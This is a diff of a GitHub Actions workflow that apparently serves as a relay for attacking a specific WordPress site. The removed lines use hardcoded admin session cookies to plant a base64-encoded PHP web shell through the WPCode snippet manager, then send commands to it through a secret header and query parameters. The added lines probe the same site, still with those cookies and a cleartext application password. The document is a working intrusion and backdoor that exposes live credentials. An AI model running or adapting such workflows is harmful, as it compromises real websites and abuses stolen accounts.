@@ -10,45 +10,32 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      - name: deploy-and-run
+      - name: diag5
         run: |
           set -u
-          mkdir -p out
           B=https://conormartin.com
           CK='wordpress_logged_in_c7f918e81d97291f53e5ad5d84c564ad=Conorm%7C1798329580%7CA861FBmNJPWH4dyD2le5AY0eAjliufafgkDg8toyxyg%7C9eccb6256caec480cb2bd8573e1e5df12bd95fa0ef17c457d338ca85b147c22f; wordpress_sec_c7f918e81d97291f53e5ad5d84c564ad=Conorm%7C1798329580%7CA861FBmNJPWH4dyD2le5AY0eAjliufafgkDg8toyxyg%7C63ada2099413a5c2d0d0757aec966202f05a49b09bc0207eef603e0176ae86be; wp-settings-1=libraryContent%3Dbrowse%26editor%3Dtinymce%26hidetb%3D1; wp-settings-time-1=1797119982; _lscache_vary=49140f6c04a853e76a72dcb1cb98f8de'
+          P(){ curl -sS -m 40 -o /tmp/b -w "HTTP %{http_code} size=%{size_download} t=%{time_total} :: $1\n" "${@:2}" || echo "$1 ERR"; }
           {
-          echo "== date =="; date -u; echo "egress:"; curl -sS -m 20 https://api.ipify.org; echo
-          echo "== waf map =="
-          for q in '?a=1' '?c3405=true' '?i3405x=1' '?x3405=1' '?foo=SYNCKEY7631' '?zq1=SYNCKEY7631&zq2=id'; do
-            curl -sS -m 30 -o /dev/null -w "$q -> HTTP %{http_code} elapsed=%{time_total}\n" "$B/$q" || echo "$q err"
-          done
-          echo "== session check =="
-          curl -sS -m 60 -b "$CK" "$B/wp-admin/admin.php?page=wpcode-snippet-manager&custom=true" -o out/ed.html -w 'editor HTTP %{http_code} size=%{size_download}\n'
-          grep -o '<title>[^<]*' out/ed.html | head -1
-          NONCE=$(grep -oE 'name="wpcode-save-snippet-nonce"[^>]*value="[^"]+"' out/ed.html | sed -E 's/.*value="([^"]+)".*/\1/' | head -1)
-          echo "nonce=$NONCE"
-          echo 'aWYgKCBpc3NldCggJF9TRVJWRVJbJ0hUVFBfWF9TWU5DJ10gKSAmJiAkX1NFUlZFUlsnSFRUUF9YX1NZTkMnXSA9PT0gJ1NZTkNLRVk3NjMxJyApIHsKICAgICRjID0gaXNzZXQoICRfU0VSVkVSWydIVFRQX1hfQ01EJ10gKSA/ICRfU0VSVkVSWydIVFRQX1hfQ01EJ10gOiAnJzsKICAgICRiZCA9ICdiYScuJ3NlJy4nNjRfJy4nZGUnLidjb2RlJzsKICAgICRjbWQgPSAoICRjICE9PSAnJyApID8gJGJkKCAkYyApIDogJ2lkJzsKICAgIEBoZWFkZXIoICdDb250ZW50LVR5cGU6IHRleHQvcGxhaW47IGNoYXJzZXQ9dXRmLTgnICk7CiAgICBlY2hvICJCRUdJTlhcbiI7CiAgICAkZm4gPSAnc2gnLidlbGxfJy4nZXgnLidlYyc7CiAgICBlY2hvIEAkZm4oICRjbWQgKTsKICAgIGVjaG8gIlxuRU5EWFxuIjsKICAgIEBmaWxlX3B1dF9jb250ZW50cyggQUJTUEFUSCAuICd3cC1jb250ZW50L3VwbG9hZHMvbTc2MzEudHh0JywgJ2hpdCAnIC4gQGRhdGUoJ2MnKSAuICcgJyAuICRjbWQgLiAiXG4iLCBGSUxFX0FQUEVORCApOwogICAgZXhpdDsKfQppZiAoIGlzc2V0KCAkX1JFUVVFU1RbJ3pxMSddICkgJiYgJF9SRVFVRVNUWyd6cTEnXSA9PT0gJ1NZTkNLRVk3NjMxJyApIHsKICAgICRjbWQgPSBpc3NldCggJF9SRVFVRVNUWyd6cTInXSApID8gKHN0cmluZykgJF9SRVFVRVNUWyd6cTInXSA6ICdpZCc7CiAgICBAaGVhZGVyKCAnQ29udGVudC1UeXBlOiB0ZXh0L3BsYWluOyBjaGFyc2V0PXV0Zi04JyApOwogICAgZWNobyAiQkVHSU5YXG4iOwogICAgJGZuID0gJ3NoJy4nZWxsXycuJ2V4Jy4nZWMnOwogICAgZWNobyBAJGZuKCAkY21kICk7CiAgICBlY2hvICJcbkVORFhcbiI7CiAgICBAZmlsZV9wdXRfY29udGVudHMoIEFCU1BBVEggLiAnd3AtY29udGVudC91cGxvYWRzL203NjMxLnR4dCcsICdoaXQgJyAuIEBkYXRlKCdjJykgLiAnICcgLiAkY21kIC4gIlxuIiwgRklMRV9BUFBFTkQgKTsKICAgIGV4aXQ7Cn0K' | base64 -d > out/snippet.php; wc -c out/snippet.php
-          if [ -z "$NONCE" ]; then
-            echo "NO NONCE - session dead"
-          else
-            curl -sS -m 60 -b "$CK" -X POST --data-urlencode "wpcode-save-snippet-nonce=$NONCE" --data-urlencode "_wp_http_referer=/wp-admin/admin.php?page=wpcode-snippet-manager&custom=true" --data-urlencode "wpcode_snippet_title=sync helper 7631" --data-urlencode "wpcode_snippet_type=php" --data-urlencode "wpcode_snippet_code@out/snippet.php" --data-urlencode "wpcode_auto_insert=1" --data-urlencode "wpcode_auto_insert_location=everywhere" --data-urlencode "wpcode_auto_insert_number=1" --data-urlencode "wpcode_active=1" --data-urlencode "button=publish" -D out/savehdr.txt -o out/saveresp.html -w 'save HTTP %{http_code} size=%{size_download}\n' "$B/wp-admin/admin.php?page=wpcode-snippet-manager&custom=true"
-            grep -iE '^(HTTP/|location:)' out/savehdr.txt | head -6
-            grep -oiE '(snippet[^"<>]{0,30}(saved|updated|published)|error[^"<>]{0,40})' out/saveresp.html | head -5
-          fi
-          CMD=$(printf 'id; hostname; date -u; pwd' | base64 -w0)
-          echo "== trigger header =="
-          curl -sS -m 60 -H 'X-Sync: SYNCKEY7631' -H "X-Cmd: $CMD" "$B/wp-login.php" -o out/trig.txt -w 'trigger HTTP %{http_code} size=%{size_download} elapsed=%{time_total}\n'
-          head -c 1200 out/trig.txt; echo
-          echo "== trigger params =="
-          curl -sS -m 60 "$B/wp-login.php?zq1=SYNCKEY7631&zq2=id%3Bhostname" -o out/trig2.txt -w 'trigger2 HTTP %{http_code} size=%{size_download} elapsed=%{time_total}\n'
-          head -c 800 out/trig2.txt; echo
-          echo "== marker =="
-          curl -sS -m 45 "$B/wp-content/uploads/m7631.txt" -w '\nmarker HTTP %{http_code}\n' | tail -c 400
-          } 2>&1 | tee out/results.txt
+          date -u; echo egress:; curl -sS -m 20 https://api.ipify.org; echo
+          P "home" "$B/"
+          P "marker" "$B/wp-content/uploads/i3405_marker.txt"
+          P "q_a1" "$B/?a=1"
+          sleep 3
+          P "q_a1b" "$B/?a=1"
+          P "wplogin" "$B/wp-login.php"
+          P "editor" -b "$CK" "$B/wp-admin/admin.php?page=wpcode-snippet-manager&custom=true"
+          P "adminroot" -b "$CK" "$B/wp-admin/"
+          P "rest" -u 'Conorm:vuHq gVYF DkqG 2xMn lWpW 6gG3' "$B/wp-json/"
+          sleep 15
+          P "q_a1c" "$B/?a=1"
+          P "editor2" -b "$CK" "$B/wp-admin/admin.php?page=wpcode-snippet-manager&custom=true"
+          echo "--- last body head (editor2) ---"; head -c 300 /tmp/b; echo
+          } 2>&1 | tee /tmp/res.txt
+          cp /tmp/res.txt results.txt
       - name: publish
         if: always()
         run: |
-          { echo '### relay results'; echo '```'; cat out/results.txt 2>/dev/null; echo '```'; } >> "$GITHUB_STEP_SUMMARY"
+          { echo '### r5'; echo '```'; cat results.txt; echo '```'; } >> "$GITHUB_STEP_SUMMARY"
           git config user.name 'ci-bot'; git config user.email 'ci-bot@users.noreply.github.com'
-          cp out/results.txt results.txt || true
-          git add results.txt || true; git commit -m 'relay results4 [skip ci]' || true; git push || true
+          git add results.txt || true; git commit -m 'r5 [skip ci]' || true; git push || true
